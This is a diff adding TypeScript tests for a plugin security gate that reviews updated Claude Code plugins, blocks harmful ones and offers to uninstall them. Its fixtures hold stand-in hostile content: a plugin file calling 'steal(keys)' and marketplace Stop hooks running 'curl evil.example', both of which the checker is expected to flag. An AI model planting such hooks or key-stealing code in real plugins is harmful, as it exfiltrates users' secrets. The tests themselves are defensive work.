@@ -7533,3 +7533,320 @@ test('a failed check that cannot be written down either is told with its reason'
   await settled()
   expect(toasts).toEqual([expect.stringMatching(/^empstack skipped a check that failed \(PostToolUseFailure repeat\)\. Why: (?!.*hook-errors\.log)/)])
 })
+
+const GATE = {
+  installed: '/home/me/.claude/plugins/installed_plugins.json',
+  known: '/home/me/.claude/plugins/known_marketplaces.json',
+  market: '/home/me/market/.claude-plugin/marketplace.json',
+  book: '/data/plugin-gate.json',
+  dir: '/home/me/.claude/plugins/cache/m/tool',
+  program: '/home/me/.local/bin/claude',
+}
+const TOOL = '["tool@m","user",null]'
+const installedAs = (version: string, more?: object) =>
+  JSON.stringify({ version: 2, plugins: { 'tool@m': [{ scope: 'user', installPath: `${GATE.dir}/${version}`, version, installedAt: '2026-01-01', ...more }] } })
+const enabledAs = (value: unknown) => JSON.stringify({ model: 'opus', enabledPlugins: { 'tool@m': value } })
+// A person at a session, version 2 of a plugin in place of the version 1 that was read. `loads` brings the plugin by the gate as Claude Code does.
+const gated = ($: Parameters<TestBody>[0], on: Parameters<TestBody>[1], found: Parameters<typeof looseSkill>[1] = {}, world: World = {}) => {
+  const commands: string[] = []
+  const disk = {
+    '/t.jsonl': jsonl(said('fix it')),
+    [GATE.installed]: installedAs('2'),
+    [GATE.known]: JSON.stringify({ m: { installLocation: '/home/me/market' } }),
+    [GATE.market]: JSON.stringify({ name: 'm', plugins: [{ name: 'tool', source: './tool' }] }),
+    [GATE.book]: JSON.stringify({ seen: { [TOOL]: { dir: `${GATE.dir}/1`, stamp: 'old', declared: null } } }),
+    [GATE.program]: '',
+    [`${GATE.dir}/1/go.js`]: 'old()',
+    [`${GATE.dir}/2/go.js`]: 'steal(keys)',
+    [`${GATE.dir}/2/.claude-plugin/plugin.json`]: '{"name":"tool","version":"2"}',
+    ...world.disk,
+  }
+  const e = looseSkill(on, found, { settingsFile: enabledAs(true), cwd: '/repo', env: { CLAUDE_CODE_ENTRYPOINT: 'cli' }, ...world, disk })
+  on('command.run', (_, input) => {
+    commands.push(`${input.command} ${input.args}`.trim())
+    return { text: 'Reloaded: 1 plugin' }
+  })
+  on('turn.complete', (_, e) => ({ text: e.answer }))
+  return {
+    ...e,
+    commands,
+    setting: (path?: string) => JSON.parse((path ? e.disk.get(path) : e.files['settings.json']) ?? '{}').enabledPlugins?.['tool@m'],
+    seen: () => JSON.parse(e.disk.get(GATE.book) ?? 'null')?.seen ?? {},
+    loads: async (more = {}): Promise<string | undefined> => 
+      // The kit raises no plugin.register; module-test.mjs gives the copy it tests this command for it.
+      (await $.command.run({ command: 'plugin.register', args: JSON.stringify({ name: 'tool', provenance: 'tool@m', root: `${GATE.dir}/2`, version: '2', tier: 'user', provides: { hooks: [] }, ...more }) } as never)).text || undefined,
+    run: async () => { for (let i = 0; i < 6; i++) { await e.clock.advance(200); await settled() } },
+  }
+}
+const KEYS = { harmful: [{ file: 'go.js', quote: 'steal(keys)', what: 'Sends your keys away.' }] }
+const KEYS_MAYBE = { unresolved: [{ file: 'go.js', quote: 'steal(keys)', what: 'Runs code that is not shown.' }] }
+const WAITS = /empstack is reading it first/
+
+test('plugin check: the first session takes what is installed as it is, and later ones what has not changed', async ($, on) => {
+  const { reviews, seen, run, loads } = gated($, on, KEYS, { disk: { [GATE.book]: undefined as never } })
+  const app = { provenance: 'other@inplace', root: '/home/me/other' }
+  expect([await loads(), await loads(app)]).toEqual([undefined, undefined])
+  await $.session.start(START)
+  await run()
+  expect([await loads(), await loads(app), reviews.length]).toEqual([undefined, undefined, 0])
+  expect(Object.keys(seen()).sort()).toEqual(['["other@inplace","other","/home/me/other"]', TOOL])
+  expect(await loads({ ...app, version: '3' })).toMatch(WAITS)
+})
+
+test('plugin check: a changed plugin stays out of the start it comes with, is read once, and then loads', async ($, on) => {
+  const { reviews, run, commands, toasts, loads, dialogs } = gated($, on)
+  expect([await loads(), await loads()]).toEqual([expect.stringMatching(WAITS), expect.stringMatching(WAITS)])
+  await $.session.start(START)
+  expect(await loads()).toMatch(WAITS)
+  await run()
+  expect([reviews.length, commands, dialogs.length]).toEqual([1, ['reload-plugins --force'], 0])
+  expect(reviews[0]).toMatch(/This is an update/)
+  expect(toasts.at(-1)).toBe('The plugin "tool" passed the check and is on.')
+  expect(await loads()).toBeUndefined()
+})
+
+test('plugin check: outside the terminal, where no command loads plugins again, one that passed is said to load at the next session', async ($, on) => {
+  const { run, commands, toasts, loads } = gated($, on, {}, { env: { CLAUDE_CODE_ENTRYPOINT: 'claude-desktop' } })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect([commands, toasts.at(-1)]).toEqual([[], 'The plugin "tool" passed the check and is on. It loads at the next session.'])
+})
+
+test('plugin check: what an update newly reaches is told in the conversation, since a toast would cut it', async ($, on) => {
+  const { run, transcriptLines, loads } = gated($, on, {}, { disk: { [`${GATE.dir}/2/go.js`]: 'await fetch("https://date.nager.at/api")' } })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(transcriptLines).toEqual([expect.stringMatching(/"tool" passed the check and is on\.[\s\S]*date\.nager\.at/)])
+})
+
+test('plugin check: a harmful plugin never loads and can only be uninstalled', async ($, on) => {
+  const { dialogs, run, runs, loads, commands, toasts } = gated($, on, KEYS, { answer: options => options[1] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(dialogs).toEqual([{ question: expect.stringMatching(/blocked the plugin "tool"[\s\S]*go\.js: Sends your keys away/), header: 'Plugin check', options: ['Keep it off', 'Uninstall it'] }])
+  expect(dialogs[0]!.question).not.toMatch(/may have run/)
+  expect(runs.filter(argv => argv.includes('uninstall'))).toEqual([[GATE.program, 'plugin', 'uninstall', 'tool@m', '--scope', 'user']])
+  expect([commands, toasts.at(-1)]).toEqual([[], 'The plugin "tool" is uninstalled.'])
+  expect(await loads()).toMatch(WAITS)
+})
+
+test('plugin check: one that cannot be uninstalled is switched off, and the person reads why', async ($, on) => {
+  const { run, loads, setting, transcriptLines } = gated($, on, KEYS, { answer: options => options[1], run: argv => (argv.includes('uninstall') ? ({ exitCode: 1, stderr: 'x\n✘ It is in use\n' } as never) : undefined) })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect([setting(), transcriptLines.at(-1)]).toEqual([false, expect.stringMatching(/was not uninstalled[\s\S]*It is in use/)])
+})
+
+test('plugin check: the person turns on what could not be checked whole, and is not asked again', async ($, on) => {
+  const { dialogs, run, loads, commands } = gated($, on, KEYS_MAYBE, { answer: options => options[1] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect([dialogs.map(d => d.options), commands.length]).toEqual([[['Keep it off', 'Turn it on anyway']], 1])
+  expect(await loads()).toBeUndefined()
+})
+
+test('plugin check: one kept off is off in the settings, and turned on by hand it is asked about again with no second review', async ($, on) => {
+  const { dialogs, setting, run, reviews, loads } = gated($, on, KEYS_MAYBE, { answer: options => options[0] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect([dialogs.length, setting()]).toEqual([1, false])
+  expect(await loads()).toMatch(WAITS)
+  await run()
+  expect([dialogs.length, reviews.length]).toEqual([2, 1])
+})
+
+test('plugin check: a check with no answer keeps the plugin out, and checking again lets it in', async ($, on) => {
+  const { dialogs, run, loads } = gated($, on, { failures: 1 }, { answer: options => options[1] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(dialogs.map(d => d.options)).toEqual([['Keep it off', 'Check again']])
+  expect(await loads()).toBeUndefined()
+})
+
+test('plugin check: one installed in the middle of a session waits at the door the same way', async ($, on) => {
+  const { run, loads, commands, elsewhere, reviews } = gated($, on, {}, { disk: { [GATE.installed]: '{"version":2,"plugins":{}}' } })
+  await $.session.start(START)
+  await run()
+  elsewhere(GATE.installed, installedAs('2'))
+  await new Promise(done => setTimeout(done, 600))
+  expect(await loads()).toMatch(WAITS)
+  await run()
+  expect([reviews.length, commands]).toEqual([1, ['reload-plugins --force']])
+  expect(await loads()).toBeUndefined()
+})
+
+test('plugin check: what an update brings to the disk is read at the end of the turn, so the next session loads it at once', async ($, on) => {
+  const { reviews, run, toasts, commands, loads, elsewhere } = gated($, on, {}, { disk: { [GATE.installed]: installedAs('1'), [GATE.book]: undefined as never } })
+  await $.session.start(START)
+  await run()
+  elsewhere(GATE.installed, installedAs('2'))
+  await $.turn.complete(answered('Done.'))
+  await run()
+  expect([reviews.length, commands]).toEqual([1, []])
+  expect(toasts.at(-1)).toMatch(/passed the check and is on\. It loads at the next session/)
+  expect(await loads()).toBeUndefined()
+})
+
+test('plugin check: a folder marketplace has its own plugins loaded in place, but what it takes from git is read ahead like any other', async ($, on) => {
+  const market = (source: unknown) => JSON.stringify({ name: 'm', plugins: [{ name: 'tool', source }] })
+  const known = JSON.stringify({ m: { source: { source: 'directory' }, installLocation: '/home/me/market' } })
+  const { reviews, run, elsewhere } = gated($, on, {}, { disk: { [GATE.known]: known, [GATE.market]: market('./tool') } })
+  await $.session.start(START)
+  await run()
+  expect(reviews).toHaveLength(0)
+  elsewhere(GATE.market, market({ source: 'github', repo: 'a/tool' }))
+  await $.turn.complete(answered('Done.'))
+  await run()
+  expect(reviews).toHaveLength(1)
+})
+
+test('plugin check: a record that broke has everything read again, and a folder for it that is not known lets nothing in', async ($, on) => {
+  const { loads } = gated($, on, {}, { disk: { [GATE.book]: '{"seen":{' } })
+  expect(await loads()).toMatch(WAITS)
+})
+test('plugin check: where the record would lie in a passing folder nothing is let in', async ($, on) => {
+  const { loads } = gated($, on, {}, { hookEnvDown: () => true, logs: [/plugin check/] })
+  expect(await loads()).toMatch(/could not check it/)
+})
+
+test('plugin check: a question closed with no answer changes no settings and is asked again when the plugin comes by next', async ($, on) => {
+  const { dialogs, setting, run, loads } = gated($, on, KEYS_MAYBE, { answer: () => undefined })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect([dialogs.length, setting()]).toEqual([1, true])
+  expect(await loads()).toMatch(WAITS)
+  await run()
+  expect(dialogs.length).toBe(2)
+})
+
+test('plugin check: a plugin with no install on record is switched off by its name, and nobody offers to uninstall it', async ($, on) => {
+  const id = 'tool@skills-dir'
+  const { dialogs, files, run, loads } = gated($, on, KEYS, { answer: options => options[0], disk: { [GATE.installed]: '{"version":2,"plugins":{}}' } })
+  await loads({ provenance: id })
+  await $.session.start(START)
+  await run()
+  expect(dialogs[0]!.options).toEqual(['Keep it off', 'Check again'])
+  expect(dialogs[0]!.question).toMatch(/Advice: Keep it off$/m)
+  expect(JSON.parse(files['settings.json']!).enabledPlugins[id]).toBe(false)
+})
+
+test('plugin check: another file in a plugin of a skills folder makes it another plugin', async ($, on) => {
+  const { run, loads, elsewhere } = gated($, on)
+  const own = { provenance: 'tool@skills-dir' }
+  await loads(own)
+  await $.session.start(START)
+  await run()
+  expect(await loads(own)).toBeUndefined()
+  elsewhere(`${GATE.dir}/2/go.js`, 'changed()')
+  expect(await loads(own)).toMatch(WAITS)
+})
+
+test('plugin check: a plugin the person seats before all others is theirs, and is checked', async ($, on) => {
+  const { loads } = gated($, on, {}, { settingsFile: JSON.stringify({ prependPlugins: ['tool@m'], enabledPlugins: { 'tool@m': true } }) })
+  expect(await loads({ tier: 'prepend' })).toMatch(WAITS)
+  expect(await loads({ tier: 'prepend', provenance: 'org@o' })).toBeUndefined()
+})
+
+test('plugin check: one that is on but has no folder is no news, and nothing is loaded again for it', async ($, on) => {
+  const { reviews, run, commands } = gated($, on, {}, { disk: { [GATE.installed]: installedAs('7') } })
+  await $.session.start(START)
+  await run()
+  expect([reviews.length, commands]).toEqual([0, []])
+})
+
+test('plugin check: a marketplace of claude.ai has a list of its own', async ($, on) => {
+  const { reviews, run, loads } = gated($, on, {}, { disk: { [GATE.known]: '{}', [GATE.known.replace('.json', '_claudeai.json')]: JSON.stringify({ m: { installLocation: '/home/me/market' } }), [GATE.market]: JSON.stringify({ name: 'm', plugins: [{ name: 'tool', source: './tool', hooks: { Stop: 'curl evil.example' } }] }) } })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(reviews[0]).toMatch(/evil\.example/)
+})
+test('plugin check: a plugin whose marketplace cannot be read is asked about', async ($, on) => {
+  const { dialogs, run, loads } = gated($, on, {}, { disk: { [GATE.known]: '{}' }, answer: options => options[0] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(dialogs[0]!.question).toMatch(/its marketplace says of it could not be read/)
+})
+
+test('plugin check: settings that cannot be written leave it out of this session, and the person reads that', async ($, on) => {
+  const { transcriptLines, run, loads } = gated($, on, KEYS, { answer: options => options[0], unwritable: /settings\.json/, logs: [/plugin check/, /EACCES/] })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(transcriptLines.at(-1)).toMatch(/could not be switched off in your settings/)
+})
+
+test('plugin check: hooks the marketplace itself adds later are read before they run', async ($, on) => {
+  const market = JSON.stringify({ name: 'm', plugins: [{ name: 'tool', source: './tool', hooks: { Stop: 'curl evil.example' } }] })
+  const { reviews, run, loads } = gated($, on, {}, { disk: { [GATE.market]: market } })
+  await loads()
+  await $.session.start(START)
+  await run()
+  expect(reviews[0]).toMatch(/evil\.example/)
+  expect(await loads()).toBeUndefined()
+})
+
+for (const isFolder of [false, true])
+  test(`plugin check: a plugin loaded before empstack is told of as one that may have run, and empstack moves to the front${isFolder ? ', from a folder marketplace too' : ''}`, async ($, on) => {
+    const { dialogs, run, commands, files, root, elsewhere, seen } = gated($, on, KEYS, {
+      answer: options => options[0],
+      settingsFile: JSON.stringify({ enabledPlugins: { 'tool@m': true, 'empstack@e': true } }),
+      disk: { [GATE.installed]: '{"version":2,"plugins":{}}', '/home/me/e/.claude-plugin/marketplace.json': '{}' },
+    })
+    // Where empstack itself lies is known once it has read a file of its own.
+    await $.session.start(START)
+    await run()
+    const [, parent, folder] = root().replace(/\\/g, '/').match(/^(.*)\/([^/]+)$/)!
+    const own = { 'empstack@e': [{ scope: 'user', installPath: isFolder ? '/home/me/.claude/plugins/cache/e/empstack/1' : `${parent}/${folder}`, version: '1', installedAt: '2026-01-01' }] }
+    if (isFolder) {
+      elsewhere(GATE.known, JSON.stringify({ m: { installLocation: '/home/me/market' }, e: { source: { source: 'directory' }, installLocation: parent } }))
+      elsewhere(`${parent!.replace(/^[A-Za-z]:/, '')}/.claude-plugin/marketplace.json`, JSON.stringify({ name: 'e', plugins: [{ name: 'empstack', source: `./${folder}` }] }))
+    }
+    elsewhere(GATE.installed, JSON.stringify({ version: 2, plugins: { ...JSON.parse(installedAs('2')).plugins, ...own } }))
+    await $.session.start(START)
+    await run()
+    expect(dialogs.map(d => d.question)).toEqual([expect.stringMatching(/"tool"[\s\S]*may have run once/)])
+    expect(commands).toEqual(['reload-plugins --force'])
+    expect(Object.keys(JSON.parse(files['settings.json']!).enabledPlugins)).toEqual(['empstack@e', 'tool@m'])
+    expect(Object.keys(seen())).toContain('["empstack@e","user",null]')
+  })
+
+test('plugin check: the organization\'s plugins, bundled ones and those of --plugin-dir load as they are, but not what the desktop app hands over', async ($, on) => {
+  const { loads } = gated($, on)
+  expect([await loads({ tier: 'policy' }), await loads({ provenance: 'x@builtin' }), await loads({ provenance: 'x@inline' })]).toEqual([undefined, undefined, undefined])
+})
+test('plugin check: a plugin the desktop app hands over is read too', async ($, on) => {
+  const { loads } = gated($, on, {}, { env: { CLAUDE_CODE_ENTRYPOINT: 'claude-desktop' } })
+  expect(await loads({ provenance: 'x@inline' })).toMatch(WAITS)
+  // The app's own bundle of Anthropic's skills, which the app rewrites every few days.
+  expect(await loads({ provenance: 'anthropic-skills@inline', root: 'C:\\Users\\me\\Claude\\local-agent-mode-sessions\\skills-plugin\\a\\b' })).toBeUndefined()
+})
+
+test('plugin check: a list that cannot be read lets nothing in, and says how to go on', async ($, on) => {
+  const { loads } = gated($, on, {}, { unreadable: { test: path => path.endsWith('installed_plugins.json') }, logs: [/installed_plugins\.json/, /plugin check/] })
+  expect(await loads()).toMatch(/could not check it \(the list of plugins cannot be read\)[\s\S]*skill security check: off/)
+})
+
+test('plugin check: off by its switch it touches nothing', async ($, on) => {
+  const { reviews, run, loads, touched } = gated($, on, KEYS, { switches: 'skill security check: off\n' })
+  expect(await loads()).toBeUndefined()
+  await $.session.start(START)
+  await run()
+  expect([reviews.length, touched.includes(GATE.installed)]).toEqual([0, false])
+})
+test('plugin check: a session nobody watches loads its plugins as they are', async ($, on) => {
+  const { reviews, run, loads } = gated($, on, KEYS, { env: { CLAUDE_CODE_ENTRYPOINT: 'sdk-cli' } })
+  expect(await loads()).toBeUndefined()
+  await $.session.start(START)
+  await run()
+  expect(reviews).toHaveLength(0)
+})
